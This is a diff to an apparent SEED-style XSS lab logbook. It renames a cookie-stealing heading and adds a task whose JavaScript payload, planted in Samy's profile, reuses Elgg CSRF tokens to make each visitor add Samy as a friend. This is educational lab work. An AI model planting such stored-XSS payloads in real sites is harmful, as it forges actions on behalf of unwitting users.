@@ -29,7 +29,7 @@ We inputted the script into the brief description section of alice's profile. Th
 
 ![image](assets/logbook7/task2.png)
 
-### Task 3 - Stealing Cookies from the Victim’s Machine
+### Task 3 - Stealing Cookies from the Victim's Machine
 
 Like in the previous task we have to embed the script in alice's profile and confirm the success of the attack using bob.
 The script used for this task:
@@ -56,4 +56,31 @@ Referer: http://www.seed-server.com/profile/alice
 
 ![image](assets/logbook7/task3.png)
 
-### Task 4
+### Task 4 - Becoming the Victim's Friend
+
+For this task, we need to create an XSS script that automatically adds the current user as a friend of Samy.
+
+By inspecting the HTML code of the page, we can identify the endpoint for adding a new friend by checking the `href` attribute in the "Add friend" button's `<a>` tag.
+
+![image](assets/logbook7/task4-1.png)
+
+To build the malicious script, we use the provided template and update the `sendurl` variable to include the correct endpoint and required tokens. This script should be placed in any input field of Samy's profile.
+
+```javascript
+<script type="text/javascript">
+    window.onload = function () {
+        var Ajax = null;
+        var ts = "&__elgg_ts=" + elgg.security.token.__elgg_ts;
+        var token = "&__elgg_token=" + elgg.security.token.__elgg_token;
+        var sendurl = "http://www.seed-server.com/action/friends/add?friend=59" + ts + token + ts + token;
+
+        Ajax = new XMLHttpRequest();
+        Ajax.open("GET", sendurl, true);
+        Ajax.send();
+    }
+</script>
+```
+
+Now, whenever a user visits Samy's profile, the script will execute and automatically add Samy as a friend.
+
+![image](assets/logbook7/task4-2.png)
